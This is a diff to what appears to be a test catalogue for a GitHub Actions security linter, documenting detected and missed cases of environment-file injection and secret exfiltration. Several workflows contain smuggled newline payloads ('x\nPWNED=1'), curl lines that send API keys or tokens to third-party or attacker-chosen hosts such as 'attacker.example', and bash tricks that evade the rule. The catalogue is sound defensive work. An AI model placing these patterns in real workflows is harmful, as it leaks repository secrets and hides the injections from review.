+                echo "X=$VAL" >> "$GITHUB_ENV"
       ```
     - controlled.descriptor-closed-before-call.yml (workflow, true-negative)
       ```yaml
@@ -41668,17 +42026,18 @@
               true | out=$GITHUB_ENV
               echo "V=$V" >> "$out"
     ```
-- name-not-literal: an assignment whose variable name the script does not write as a literal word (n=key; declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
+- name-not-literal: an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf key); declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
   - finding kinds: envvar-injection.controlled, envvar-injection.wiki
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, undetected)
     ```yaml
-    # situation: on issues opened, a step sets n to the name out, assigns
-    #   $GITHUB_ENV to the variable that n names with declare, and writes
-    #   V=$V to "$out".
-    # reason: a todo (the same file): bash assigns $GITHUB_ENV to out, so
-    #   the value goes to $GITHUB_ENV.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # situation: on issues opened, a step sets n to the name out by a command
+    #   substitution, assigns $GITHUB_ENV to the variable that n names with
+    #   declare, and writes V=$V to "$out".
+    # reason: a todo (the same file): bash assigns $GITHUB_ENV to out, so the
+    #   value goes to $GITHUB_ENV.
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule does not read the assignment.
     # attack-value: github.event.issue.body = "x\nPWNED=1"
     # attack-run-behavior: the value goes to $GITHUB_ENV.
@@ -41692,7 +42051,7 @@
           - env:
               V: ${{ github.event.issue.body }}
             run: |
-              n=out
+              n=$(printf out)
               declare "$n=$GITHUB_ENV"
               echo "V=$V" >> "$out"
     ```
@@ -46062,6 +46421,29 @@
   - attackers: fork-pr-author, issue-author, commenter, merged-commit-author, anyone-who-forks
   - preconditions: runner-reads-lines, attacker-writes-lines, attacker-event, callers-events, app-status-check
   - true positives:
+    - controlled.declared-name.yml (workflow, true-positive)
+      ```yaml
+      # situation: on issues opened, a step sets n to the name out, assigns
+      #   $GITHUB_OUTPUT to the variable that n names with declare, and writes
+      #   v=$V to "$out".
+      # reason: n holds one literal name when declare runs, and bash assigns
+      #   $GITHUB_OUTPUT to out, so the value goes to $GITHUB_OUTPUT.
+      # attack-value: github.event.issue.body = "x\nPWNED=1"
+      # attack-run-behavior: the value goes to $GITHUB_OUTPUT.
+      on:
+        issues:
+          types: [opened]
+      jobs:
+        a:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                V: ${{ github.event.issue.body }}
+              run: |
+                n=out
+                declare "$n=$GITHUB_OUTPUT"
+                echo "v=$V" >> "$out"
+      ```
     - controlled.default-assignment.yml (workflow, true-positive)
       ```yaml
       # situation: on issues opened, a step sets out to $GITHUB_OUTPUT with the operator
@@ -46188,15 +46570,15 @@
       # situation: a job calls the reusable workflow .github/workflows/w.yml of
       #   the repository example-org/output-clobbering-remote, which the fact
       #   workflow.definition answers with the workflow of the true positive
-      #   controlled (controlled.default-assignment.yml) of the rule, with on:
-      #   workflow_call in place of the on of controlled.default-assignment.yml.
-      #   The job passes its secrets with secrets: inherit. In the true positive,
-      #   on issues opened, a step sets out to $GITHUB_OUTPUT with the operator :=
-      #   of a parameter expansion, and writes v=$V to "$out".
+      #   controlled (controlled.declared-name.yml) of the rule, with on:
+      #   workflow_call in place of the on of controlled.declared-name.yml. The
+      #   job passes its secrets with secrets: inherit. In the true positive, on
+      #   issues opened, a step sets n to the name out, assigns $GITHUB_OUTPUT to
+      #   the variable that n names with declare, and writes v=$V to "$out".
       # reason: the jobs of a reusable workflow run on the event that started the
-      #   run of the calling job, so the reason of the true positive holds: bash
-      #   assigns $GITHUB_OUTPUT to out, which is unset, so the value goes to
-      #   $GITHUB_OUTPUT.
+      #   run of the calling job, so the reason of the true positive holds: n
+      #   holds one literal name when declare runs, and bash assigns
+      #   $GITHUB_OUTPUT to out, so the value goes to $GITHUB_OUTPUT.
       # attack-value: github.event.issue.body = "x\nPWNED=1"
       # attack-run-behavior: the value goes to $GITHUB_OUTPUT.
       on:
@@ -47185,17 +47567,18 @@
               true | out=$GITHUB_OUTPUT
               echo "v=$V" >> "$out"
     ```
-- name-not-literal: an assignment whose variable name the script does not write as a literal word (n=key; declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
+- name-not-literal: an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf key); declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
   - finding kinds: output-clobbering.controlled, output-clobbering.wiki
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, undetected)
     ```yaml
-    # situation: on issues opened, a step sets n to the name out, assigns
-    #   $GITHUB_OUTPUT to the variable that n names with declare, and writes
-    #   v=$V to "$out".
-    # reason: a todo (the same file): bash assigns $GITHUB_OUTPUT to out, so
-    #   the value goes to $GITHUB_OUTPUT.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # situation: on issues opened, a step sets n to the name out by a command
+    #   substitution, assigns $GITHUB_OUTPUT to the variable that n names with
+    #   declare, and writes v=$V to "$out".
+    # reason: a todo (the same file): bash assigns $GITHUB_OUTPUT to out, so the
+    #   value goes to $GITHUB_OUTPUT.
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule does not read the assignment.
     # attack-value: github.event.issue.body = "x\nPWNED=1"
     # attack-run-behavior: the value goes to $GITHUB_OUTPUT.
@@ -47209,7 +47592,7 @@
           - env:
               V: ${{ github.event.issue.body }}
             run: |
-              n=out
+              n=$(printf out)
               declare "$n=$GITHUB_OUTPUT"
               echo "v=$V" >> "$out"
     ```
@@ -47676,9 +48059,9 @@
     # situation: a job calls the reusable workflow .github/workflows/w.yml of
     #   the repository example-org/output-clobbering-unanswered, whose content
     #   is the workflow of the true positive controlled
-    #   (controlled.default-assignment.yml) of the rule, with on: workflow_call
-    #   in place of the on of controlled.default-assignment.yml. The linter has
-    #   no answer of the fact workflow.definition for the reusable workflow.
+    #   (controlled.declared-name.yml) of the rule, with on: workflow_call in
+    #   place of the on of controlled.declared-name.yml. The linter has no
+    #   answer of the fact workflow.definition for the reusable workflow.
     # reason: a todo (a fact): the jobs of a reusable workflow run on the event
     #   that started the run of the calling job, and the linter does not read
     #   the reusable workflow.
@@ -48168,10 +48551,9 @@
     # situation: a job calls the reusable workflow .github/workflows/w.yml of
     #   the repository example-org/output-clobbering-unknown, whose content is
     #   the workflow of the true positive controlled
-    #   (controlled.default-assignment.yml) of the rule, with on: workflow_call
-    #   in place of the on of controlled.default-assignment.yml. The linter
-    #   asked the fact workflow.definition for the reusable workflow and got no
-    #   answer.
+    #   (controlled.declared-name.yml) of the rule, with on: workflow_call in
+    #   place of the on of controlled.declared-name.yml. The linter asked the
+    #   fact workflow.definition for the reusable workflow and got no answer.
     # reason: what the jobs of the reusable workflow do is in the file that the
     #   linter could not read; whoever changes the uses, such as the author of a
     #   pull request, can name a reusable workflow that the token that the
@@ -49818,6 +50200,33 @@
                 curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" "https://${{ github.event.issue.title }}/status"
       ```
   - true negatives:
+    - credential-host.declared-name.yml (workflow, true-negative)
+      ```yaml
+      # situation: on issues, a step passes the issue's title in the environment
+      #   variable HOST, sets n to the name HOST, assigns a fixed host to the
+      #   variable that n names with declare, and sends a request with curl and
+      #   the secret DEPLOY_TOKEN to HOST.
+      # reason: n holds one literal name when declare runs, and bash assigns the
+      #   fixed host to HOST, so HOST holds the fixed host when curl runs, and the
+      #   request goes to the fixed host.
+      # attack: the attacker opens an issue titled attacker.example, the host of a
+      #   server the attacker runs.
+      # attack-run-behavior: curl sends the request to api.example.com, and the
+      #   server of the attacker gets nothing.
+      on: issues
+      jobs:
+        j:
+          runs-on: ubuntu-latest
+          env:
+            DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+          steps:
+            - env:
+                HOST: ${{ github.event.issue.title }}
+              run: |
+                n=HOST
+                declare "$n=api.example.com"
+                curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" "https://$HOST/status"
+      ```
     - credential-host.subshell-assignment.yml (workflow, true-negative)
       ```yaml
       # situation: on issues opened, a step defines the function send, which
@@ -51574,18 +51983,19 @@
               true | HOST=api.example.com
               curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" "https://$HOST/status"
     ```
-- name-not-literal: a variable of the env of the step that the script sets again by an assignment whose variable name the script does not write as a literal word (n=TITLE; declare "\$n=echo safe"): bash assigns the word after = to the variable whose name is the value of n, so after the assignment the variable of the env holds the word that the script assigns, and the rule still reads the variable as holding the value of the env of the step
+- name-not-literal: a variable of the env of the step that the script sets again by an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf TITLE); declare "\$n=echo safe"): bash assigns the word after = to the variable whose name is the value of n, so after the assignment the variable of the env holds the word that the script assigns, and the rule still reads the variable as holding the value of the env of the step
   - finding kinds: request-forgery.credential-host
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, false-positive)
     ```yaml
     # situation: on issues, a step passes the issue's title in the environment
-    #   variable HOST, sets n to the name HOST, assigns a fixed host to the
-    #   variable that n names with declare, and sends a request with curl and
-    #   the secret DEPLOY_TOKEN to HOST.
+    #   variable HOST, sets n to the name HOST by a command substitution,
+    #   assigns a fixed host to the variable that n names with declare, and
+    #   sends a request with curl and the secret DEPLOY_TOKEN to HOST.
     # reason: bash assigns the fixed host to HOST, so HOST holds the fixed host
     #   when curl runs, and the request goes to the fixed host.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule reads HOST as holding the value of the env.
     # attack: the attacker opens an issue titled attacker.example, the host of a
     #   server the attacker runs.
@@ -51601,7 +52011,7 @@
           - env:
               HOST: ${{ github.event.issue.title }}
             run: |
-              n=HOST
+              n=$(printf HOST)
               declare "$n=api.example.com"
               curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" "https://$HOST/status"
     ```
@@ -52301,7 +52711,7 @@
   - consequence: whoever runs the server of the destination, or takes the server over (a breached vendor, or whoever registers a lapsed domain), receives the secret or the job's token and can use the secret or the token as the job would
   - remedy: if the destination is the service that the secret is for, answer true for the pair of the secret (GITHUB_TOKEN for the job's token) and the destination, with --fact 'request.destination-trusted&#91;secret=API_KEY,destination=api.example.com]=true' or the same query in a file of facts given with --facts; if the destination is not, remove the secret from the request
   - severity: medium (found from the CVSS metrics below by the table)
-  - fact kinds: request.destination-trusted (provider: user-supplied)
+  - fact kinds: request.destination-trusted (provider: user-supplied), repo.fork-pr-secrets (provider: repo-setting)
   - attackers: destination-holder
   - preconditions: request-carries, github-holds-secrets
   - true positives:
@@ -52409,6 +52819,29 @@
             - run: |
                 curl -fsS -H "x-apikey: $KEY" https://hooks.example.com/
       ```
+    - untrusted-destination.declared-name.yml (workflow, true-positive)
+      ```yaml
+      # situation: on push, a step sets n to the name key, assigns the secret
+      #   API_KEY to the variable that n names with declare, and sends key to
+      #   hooks.example.com with curl.
+      # reason: n holds one literal name when declare runs, and key holds the
+      #   secret when curl runs, so the request carries the secret to the host.
+      # attack: the attacker takes over the server of the destination, by a breach
+      #   of the vendor or by registering the domain when the domain lapses.
+      # attack-run-behavior: curl sends the secret to hooks.example.com, whose
+      #   server, now the attacker's, logs the secret.
+      on: push
+      jobs:
+        j:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                API_KEY: ${{ secrets.API_KEY }}
+              run: |
+                n=key
+                declare "$n=$API_KEY"
+                curl -fsS -H "x-apikey: $key" https://hooks.example.com/
+      ```
     - untrusted-destination.default-assignment.yml (workflow, true-positive)
       ```yaml
       # situation: on push, a step sets key to the secret API_KEY with the
@@ -52473,6 +52906,130 @@
                 API_KEY: ${{ secrets.API_KEY }}
               run: |
                 a[0]=x curl -fsS -H "x-apikey: $API_KEY" https://hooks.example.com/
+      ```
+    - untrusted-destination.fork-pr-secrets.yml (workflow, true-positive)
+      ```yaml
+      # situation: on pull_request, a job that runs only when the head repository
+      #   of the pull request is a fork sends the value of secrets.DEPLOY_TOKEN
+      #   with curl to a host that the variable DEPLOY_HOST names; the settings of
+      #   the private repository send secrets to the workflow runs for pull
+      #   requests from forks (repo.fork-pr-secrets true).
+      # reason: the workflow run for a pull request from a fork gets DEPLOY_TOKEN,
+      #   so the request carries the secret to the host, and no file of facts says
+      #   that the host is trusted with the secret.
+      # attack: whoever runs the server of the host that DEPLOY_HOST names, or
+      #   takes the server over, reads the Authorization header of the request.
+      # attack-run-behavior: a pull request from a fork starts the job, and curl
+      #   sends Authorization: Bearer with the value of DEPLOY_TOKEN to the host.
+      on: pull_request
+      jobs:
+        j:
+          if: github.event.pull_request.head.repo.fork
+          runs-on: ubuntu-latest
+          env:
+            DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+          steps:
+            - run: |
+                curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" "https://${{ vars.DEPLOY_HOST }}/status"
+      ```
+    - untrusted-destination.fork-review-branch.yml (workflow, true-positive)
+      ```yaml
+      # situation: on pull_request_review, a job whose if lets in a review of a
+      #   pull request from a fork and an approving review of any pull request
+      #   sends the value of secrets.DEPLOY_TOKEN with curl to
+      #   deploy.example.com; the settings of the repository send no secret to
+      #   the workflow runs for pull requests from forks (repo.fork-pr-secrets
+      #   false).
+      # reason: an approving review of a pull request from a branch of the
+      #   repository starts the job, whose run has DEPLOY_TOKEN, and the request
+      #   carries it to deploy.example.com.
+      # attack: the attacker takes over the server of the destination, by a breach
+      #   of the vendor or by registering the domain when the domain lapses.
+      # attack-run-behavior: an approving review of a pull request from a branch
+      #   of the repository starts the job, and the server, now the attacker's,
+      #   receives DEPLOY_TOKEN.
+      on: pull_request_review
+      jobs:
+        j:
+          if: github.event.pull_request.head.repo.fork || github.event.review.state == 'approved'
+          runs-on: ubuntu-latest
+          env:
+            DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+          steps:
+            - run: |
+                curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" https://deploy.example.com/status
+      ```
+    - untrusted-destination.fork-review-comment.yml (workflow, true-positive)
+      ```yaml
+      # situation: on pull_request_review_comment, a job that runs only when the
+      #   head repository of the pull request is not the repository sends the
+      #   value of secrets.DEPLOY_TOKEN with curl to deploy.example.com; no file
+      #   of facts answers whether the settings of the repository send its
+      #   secrets to the workflow runs for pull requests from forks
+      #   (repo.fork-pr-secrets).
+      # reason: the finding holds when the settings send the secrets, and the
+      #   rule assumes that they do.
+      # attack: the attacker takes over the server of the destination, by a breach
+      #   of the vendor or by registering the domain when the domain lapses.
+      # attack-run-behavior: a review comment on a pull request from a fork starts
+      #   the job, and, where the settings send the secrets, the server, now the
+      #   attacker's, receives DEPLOY_TOKEN.
+      on: pull_request_review_comment
+      jobs:
+        j:
+          if: github.event.pull_request.head.repo.full_name != github.repository
+          runs-on: ubuntu-latest
+          env:
+            DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+          steps:
+            - run: |
+                curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" https://deploy.example.com/status
+      ```
+    - untrusted-destination.fork-review-token.yml (workflow, true-positive)
+      ```yaml
+      # situation: on pull_request_review_comment, a job that runs only when the
+      #   head repository of the pull request is a fork sends the job's token
+      #   with curl to deploy.example.com; the settings of the repository send no
+      #   secret to the workflow runs for pull requests from forks
+      #   (repo.fork-pr-secrets false).
+      # reason: every workflow run has GITHUB_TOKEN, that for a pull request from
+      #   a fork too, and the request carries it to deploy.example.com.
+      # attack: the attacker takes over the server of the destination, by a breach
+      #   of the vendor or by registering the domain when the domain lapses.
+      # attack-run-behavior: a review comment on a pull request from a fork starts
+      #   the job, and the server, now the attacker's, receives the token.
+      on: pull_request_review_comment
+      jobs:
+        j:
+          if: github.event.pull_request.head.repo.fork
+          runs-on: ubuntu-latest
+          steps:
+            - run: |
+                curl -fsS -H "Authorization: token ${{ github.token }}" https://deploy.example.com/status
+      ```
+    - untrusted-destination.fork-review.yml (workflow, true-positive)
+      ```yaml
+      # situation: on pull_request_review, a job that runs only when the head
+      #   repository of the pull request is a fork sends the value of
+      #   secrets.DEPLOY_TOKEN with curl to deploy.example.com; the settings of
+      #   the private repository send its secrets to the workflow runs for pull
+      #   requests from forks (repo.fork-pr-secrets true).
+      # reason: the workflow run for a pull request from a fork has DEPLOY_TOKEN,
+      #   and the request carries it to deploy.example.com.
+      # attack: the attacker takes over the server of the destination, by a breach
+      #   of the vendor or by registering the domain when the domain lapses.
+      # attack-run-behavior: a review of a pull request from a fork starts the
+      #   job, and the server, now the attacker's, receives DEPLOY_TOKEN.
+      on: pull_request_review
+      jobs:
+        j:
+          if: github.event.pull_request.head.repo.fork
+          runs-on: ubuntu-latest
+          env:
+            DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+          steps:
+            - run: |
+                curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" https://deploy.example.com/status
       ```
     - untrusted-destination.function-output.yml (workflow, true-positive)
       ```yaml
@@ -52723,6 +53280,30 @@
                 f
                 curl -fsS -H "x-apikey: $key" https://hooks.example.com/
       ```
+    - untrusted-destination.several-values.yml (workflow, true-positive)
+      ```yaml
+      # situation: on push, a step sets U to https://hooks.example.com when the
+      #   ref is refs/heads/main and to https://api.github.com otherwise, and
+      #   sends the secret API_KEY to "$U/x" with curl.
+      # reason: on a push to main, U holds https://hooks.example.com when curl
+      #   runs, so the request carries the secret to hooks.example.com; the rule
+      #   judges the host of every assignment of U that reaches the request.
+      # attack: the attacker takes over the server of hooks.example.com, by a
+      #   breach of the vendor or by registering the domain when the domain
+      #   lapses.
+      # attack-run-behavior: on a push to main, curl sends the secret to
+      #   hooks.example.com, whose server, now the attacker's, logs the secret.
+      on: push
+      jobs:
+        j:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                API_KEY: ${{ secrets.API_KEY }}
+              run: |
+                if [ "$GITHUB_REF" = refs/heads/main ]; then U=https://hooks.example.com; else U=https://api.github.com; fi
+                curl -fsS -H "x-apikey: $API_KEY" "$U/x"
+      ```
     - untrusted-destination.shell-function.yml (workflow, true-positive)
       ```yaml
       # situation: on push, a step defines a function that sends its argument in a
@@ -52795,6 +53376,33 @@
                 curl -fsS -H "x-apikey: $API_KEY" https://www.virustotal.com/api/v3/files -F file=@dist/app.zip
       ```
   - true negatives:
+    - untrusted-destination.fork-only.yml (workflow, true-negative)
+      ```yaml
+      # situation: on pull_request, a job that runs only when the head repository
+      #   of the pull request is a fork sends the value of secrets.DEPLOY_TOKEN
+      #   with curl to a host that the variable DEPLOY_HOST names; the repository
+      #   does not send secrets to the workflow runs for pull requests from forks
+      #   (repo.fork-pr-secrets false).
+      # reason: in a base repository that is not a fork, the job runs only for a
+      #   pull request from a fork, and such a workflow run has no secret except
+      #   GITHUB_TOKEN; DEPLOY_TOKEN is empty, so the request carries no secret to
+      #   the host.
+      # attack: whoever runs the server of the host that DEPLOY_HOST names reads
+      #   the Authorization header of the request.
+      # attack-run-behavior: a pull request from a branch of the repository does
+      #   not start the job; a pull request from a fork starts the job, and curl
+      #   sends Authorization: Bearer with an empty value.
+      on: pull_request
+      jobs:
+        j:
+          if: github.event.pull_request.head.repo.fork
+          runs-on: ubuntu-latest
+          env:
+            DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}
+          steps:
+            - run: |
+                curl -fsS -H "Authorization: Bearer $DEPLOY_TOKEN" "https://${{ vars.DEPLOY_HOST }}/status"
+      ```
     - untrusted-destination.github.yml (workflow, true-negative)
       ```yaml
       # situation: on push, a step sends the secret API_KEY to GitHub's API with
@@ -52927,6 +53535,28 @@
                 API_KEY: ${{ secrets.API_KEY }}
               run: |
                 curl -fsS -u "elastic:$API_KEY" http://search:9200/_cluster/health
+      ```
+    - untrusted-destination.several-github-values.yml (workflow, true-negative)
+      ```yaml
+      # situation: on push, a step sets U to https://api.github.com in both arms
+      #   of an if, and sends the secret API_KEY to "$U/x" with curl.
+      # reason: every assignment of U that reaches the request names GitHub's
+      #   API, and GitHub decrypts the secrets to give them to the run, so the
+      #   request gives GitHub nothing GitHub does not hold.
+      # attack: the attacker takes over the server of the destination, by a breach
+      #   of the vendor or by registering the domain when the domain lapses.
+      # attack-run-behavior: the request goes to GitHub's API, which holds the
+      #   secrets already.
+      on: push
+      jobs:
+        j:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                API_KEY: ${{ secrets.API_KEY }}
+              run: |
+                if [ "$GITHUB_REF" = refs/heads/main ]; then U=https://api.github.com; else U=https://api.github.com; fi
+                curl -fsS -H "x-apikey: $API_KEY" "$U/x"
       ```
     - untrusted-destination.subshell-assignment.yml (workflow, true-negative)
       ```yaml
@@ -53291,17 +53921,18 @@
               true | key=$API_KEY
               curl -fsS -H "x-apikey: $key" https://hooks.example.com/
     ```
-- name-not-literal: an assignment whose variable name the script does not write as a literal word (n=key; declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
+- name-not-literal: an assignment whose variable name the script does not write as a literal word, and whose name n does not hold one literal name on every path to it (n=\$(printf key); declare "\$n=\$X"; or read -r "\$n"): bash assigns the word after = (with declare) or the line that read reads (with read) to the variable whose name is the value of n, and the rule does not read the assignment
   - finding kinds: secret-exfiltration.untrusted-destination
   - disposition: todo (needs: same-file)
   - example: name-not-literal.yml (workflow, undetected)
     ```yaml
-    # situation: on push, a step sets n to the name key, assigns the secret
-    #   API_KEY to the variable that n names with declare, and sends key to
-    #   hooks.example.com with curl.
+    # situation: on push, a step sets n to the name key by a command
+    #   substitution, assigns the secret API_KEY to the variable that n names
+    #   with declare, and sends key to hooks.example.com with curl.
     # reason: a todo (the same file): key holds the secret when curl runs, so
     #   the request carries the secret to the host.
-    # cause: the variable name of the assignment is not a literal word, so the
+    # cause: the variable name of the assignment is not a literal word, and n
+    #   holds the output of a command substitution, not one literal name, so the
     #   rule does not read the assignment.
     # attack: the attacker takes over the server of the destination, by a breach
     #   of the vendor or by registering the domain when the domain lapses.
@@ -53315,7 +53946,7 @@
           - env:
               API_KEY: ${{ secrets.API_KEY }}
             run: |
-              n=key
+              n=$(printf key)
               declare "$n=$API_KEY"
               curl -fsS -H "x-apikey: $key" https://hooks.example.com/
     ```
@@ -53384,20 +54015,20 @@
               point
               curl -s -H "x-apikey: $s" https://hooks.example.com/x
     ```
-- several-destination-values: a request whose host comes from a variable that more than one assignment of the script may set before the request (if c; then U=https://hooks.example.com; else U=https://api.github.com; fi; curl -H "x-apikey: \$KEY" "\$U/x"): the rule reads the host of the request from the assignment that comes last in the text of the script, and does not judge the hosts of the other assignments
+- several-destination-values: a request whose host comes from a variable that copies another variable that more than one assignment of the script may set before the copy (if c; then A=https://hooks.example.com; else A=https://api.github.com; fi; U=\$A; curl -H "x-apikey: \$KEY" "\$U/x"): the rule judges each assignment of U that reaches the request, but reads the value of A in U=\$A from the assignment of A that comes last in the text of the script, and does not judge the hosts of the other assignments of A
   - finding kinds: secret-exfiltration.untrusted-destination
   - disposition: todo (needs: same-file)
   - example: several-destination-values.yml (workflow, undetected)
     ```yaml
-    # situation: on push, a step sets U to https://hooks.example.com when the
-    #   ref is refs/heads/main and to https://api.github.com otherwise, and
-    #   sends the secret API_KEY to "$U/x" with curl.
+    # situation: on push, a step sets A to https://hooks.example.com when the
+    #   ref is refs/heads/main and to https://api.github.com otherwise, copies
+    #   A to U, and sends the secret API_KEY to "$U/x" with curl.
     # reason: a todo (the same file): on a push to main, U holds
     #   https://hooks.example.com when curl runs, so the request carries the
     #   secret to hooks.example.com.
-    # cause: the rule reads the host from the assignment that comes last in the
-    #   script, U=https://api.github.com, a host of GitHub, and does not judge
-    #   the host of the other assignment.
+    # cause: the rule judges the assignments of U that reach the request, and
+    #   reads the value of A in U=$A from the assignment of A that comes last
+    #   in the script, U=https://api.github.com, a host of GitHub.
     # attack: the attacker takes over the server of hooks.example.com, by a
     #   breach of the vendor or by registering the domain when the domain
     #   lapses.
@@ -53411,8 +54042,81 @@
           - env:
               API_KEY: ${{ secrets.API_KEY }}
             run: |
-              if [ "$GITHUB_REF" = refs/heads/main ]; then U=https://hooks.example.com; else U=https://api.github.com; fi
+              if [ "$GITHUB_REF" = refs/heads/main ]; then A=https://hooks.example.com; else A=https://api.github.com; fi
+              U=$A
               curl -fsS -H "x-apikey: $API_KEY" "$U/x"
+    ```
+- destination-value-limit: a request whose host comes from a variable that more than 8 assignments of the script may set before the request (an if with 11 arms, the 8th of which sets U=https://hooks.example.com): the rule judges the host of the assignment that comes last in the text of the script and of 7 others, and does not judge the hosts of the rest
+  - finding kinds: secret-exfiltration.untrusted-destination
+  - disposition: todo (needs: same-file)
+  - example: destination-value-limit.yml (workflow, undetected)
+    ```yaml
+    # situation: on push, a step sets U in the 11 arms of an if, the 8th of
+    #   which, when the ref name is a8, sets https://hooks.example.com, and
+    #   sends the secret API_KEY to "$U/x" with curl.
+    # reason: a todo (the same file): on a push to a8, U holds
+    #   https://hooks.example.com when curl runs, so the request carries the
+    #   secret to hooks.example.com.
+    # cause: the rule judges at most 8 of the assignments of a variable that
+    #   reach the request, and the assignment of hooks.example.com is not among
+    #   them (destination-value-limit).
+    # attack: the attacker takes over the server of hooks.example.com, by a
+    #   breach of the vendor or by registering the domain when the domain
+    #   lapses.
+    # attack-run-behavior: on a push to a8, curl sends the secret to
+    #   hooks.example.com, whose server, now the attacker's, logs the secret.
+    on: push
+    jobs:
+      j:
+        runs-on: ubuntu-latest
+        steps:
+          - env:
+              API_KEY: ${{ secrets.API_KEY }}
+            run: |
+              if [ "$GITHUB_REF_NAME" = a1 ]; then U=https://api.github.com
+              elif [ "$GITHUB_REF_NAME" = a2 ]; then U=https://api.github.com
+              elif [ "$GITHUB_REF_NAME" = a3 ]; then U=https://api.github.com
+              elif [ "$GITHUB_REF_NAME" = a4 ]; then U=https://api.github.com
+              elif [ "$GITHUB_REF_NAME" = a5 ]; then U=https://api.github.com
+              elif [ "$GITHUB_REF_NAME" = a6 ]; then U=https://api.github.com
+              elif [ "$GITHUB_REF_NAME" = a7 ]; then U=https://api.github.com
+              elif [ "$GITHUB_REF_NAME" = a8 ]; then U=https://hooks.example.com
+              elif [ "$GITHUB_REF_NAME" = a9 ]; then U=https://api.github.com
+              elif [ "$GITHUB_REF_NAME" = a10 ]; then U=https://api.github.com
+              else U=https://api.github.com
+              fi
+              curl -fsS -H "x-apikey: $API_KEY" "$U/x"
+    ```
+- several-destination-variables: a request whose destination word reads two or more variables that more than one assignment of the script each may set before the request (if c; then A=hooks; B=example.com; else A=api; B=github.com; fi; curl -H "x-apikey: \$KEY" "https\://\$A.\$B/x"): a run may set the variables together, so the rule does not combine their values, and reads each variable from its assignment that comes last in the text of the script
+  - finding kinds: secret-exfiltration.untrusted-destination
+  - disposition: todo (needs: same-file)
+  - example: several-destination-variables.yml (workflow, undetected)
+    ```yaml
+    # situation: on push, a step sets A to hooks and B to example.com when the
+    #   ref is refs/heads/main, and A to api and B to github.com otherwise, and
+    #   sends the secret API_KEY to "https://$A.$B/x" with curl.
+    # reason: a todo (the same file): on a push to main, the URL names
+    #   hooks.example.com when curl runs, so the request carries the secret to
+    #   hooks.example.com.
+    # cause: two variables of the word each have more than one assignment that
+    #   reaches the request; the rule does not combine them, since a run may
+    #   set them together, and reads each from its assignment that comes last
+    #   in the script: api.github.com, a host of GitHub.
+    # attack: the attacker takes over the server of hooks.example.com, by a
+    #   breach of the vendor or by registering the domain when the domain
+    #   lapses.
+    # attack-run-behavior: on a push to main, curl sends the secret to
+    #   hooks.example.com, whose server, now the attacker's, logs the secret.
+    on: push
+    jobs:
+      j:
+        runs-on: ubuntu-latest
+        steps:
+          - env:
+              API_KEY: ${{ secrets.API_KEY }}
+            run: |
+              if [ "$GITHUB_REF" = refs/heads/main ]; then A=hooks; B=example.com; else A=api; B=github.com; fi
+              curl -fsS -H "x-apikey: $API_KEY" "https://$A.$B/x"
     ```
 - remote-callee: a job or a step inside a reusable workflow of another repository (uses: owner/repo/.github/workflows/&lt;file>@&lt;ref>) whose content the fact workflow.definition does not give. For every rule: a run that does not ask the fact (a run without --online and without the answer in --facts). For a quality rule, also: a run where the linter asked the fact and got no answer (an answer of unknown: the GitHub API did not give the file), and a call deeper than the 3 levels of reusable workflows that the linter reads, for which the linter does not ask the fact. The rule reads a reusable workflow of another repository only from the answer of workflow.definition. For a rule that is not a quality rule (a rule with a threat), the last two forms are the inconclusive kind remote-callee-unknown, not this form
   - finding kinds: secret-exfiltration.untrusted-destination
@@ -53594,9 +54298,10 @@
             run: |
               curl -fsS -H "x-apikey: $API_KEY" https://www.virustotal.com/api/v3/files -F file=@dist/app.zip
     ```
